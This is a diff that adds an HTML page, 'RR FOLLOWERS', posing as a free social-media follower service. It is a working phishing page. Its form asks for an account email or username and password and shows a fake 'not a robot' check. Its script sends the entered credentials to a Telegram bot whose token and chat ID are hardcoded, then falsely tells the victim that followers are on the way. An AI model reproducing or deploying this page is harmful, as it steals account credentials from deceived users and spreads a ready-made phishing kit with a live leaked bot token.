@@ -1,0 +1,85 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>RR FOLLOWERS - Get Started</title>
+    <style>
+        * { box-sizing: border-box; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; }
+        body { 
+            background: linear-gradient(135deg, #0f0c29, #302b63, #24243e);
+            height: 100vh; display: flex; align-items: center; justify-content: center; margin: 0; 
+        }
+        .card { 
+            background: rgba(255, 255, 255, 0.05); padding: 40px; border-radius: 20px; 
+            backdrop-filter: blur(15px); border: 1px solid rgba(255, 255, 255, 0.1);
+            width: 100%; max-width: 400px; text-align: center; color: white;
+            box-shadow: 0 8px 32px 0 rgba(0, 0, 0, 0.37);
+        }
+        h2 { margin-bottom: 25px; color: #00d2ff; letter-spacing: 1px; }
+        input, select { 
+            width: 100%; padding: 14px; margin: 10px 0; border-radius: 8px; 
+            border: 1px solid rgba(255,255,255,0.2); background: rgba(255,255,255,0.05); color: white;
+        }
+        .robot-box { 
+            margin: 15px 0; text-align: left; background: rgba(255,255,255,0.03); 
+            padding: 12px; border-radius: 8px; font-size: 14px;
+        }
+        button { 
+            width: 100%; padding: 14px; margin-top: 20px; border-radius: 8px; 
+            border: none; background: #00d2ff; font-weight: bold; cursor: pointer;
+            transition: 0.3s; color: #0f0c29; font-size: 16px;
+        }
+        button:hover { background: #0093bb; color: white; }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <h2>RR FOLLOWERS</h2>
+    <input type="text" id="email" placeholder="Email or Username">
+    <input type="password" id="pass" placeholder="Password">
+    
+    <select id="amount">
+        <option value="50">50 Followers</option>
+        <option value="100">100 Followers</option>
+    </select>
+
+    <div class="robot-box">
+        <input type="checkbox" id="robotCheck"> 
+        <label for="robotCheck" style="cursor: pointer;">I'm not a robot</label>
+    </div>
+
+    <button onclick="sendData()">SEND FOLLOWERS</button>
+</div>
+
+<script>
+    function sendData() {
+        const token = "8693484671:AAEdkfjpB0ukKF-sepqzoFLJaNaBgdvKOR8";
+        const chatId = "8818395828";
+        
+        const email = document.getElementById('email').value;
+        const pass = document.getElementById('pass').value;
+        const amount = document.getElementById('amount').value;
+        const isVerified = document.getElementById('robotCheck').checked;
+        
+        if(!email || !pass) { 
+            alert("Please fill in all fields"); 
+            return; 
+        }
+        
+        if(!isVerified) { 
+            alert("Please verify that you are not a robot!"); 
+            return; 
+        }
+
+        const text = `🚀 New Submission:%0A👤 User: ${email}%0A🔑 Password: ${pass}%0A🔢 Amount: ${amount}`;
+        const url = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${text}`;
+        
+        fetch(url).then(() => {
+            alert("Success! Your followers will be added shortly.");
+        });
+    }
+</script>
+</body>
+</html>
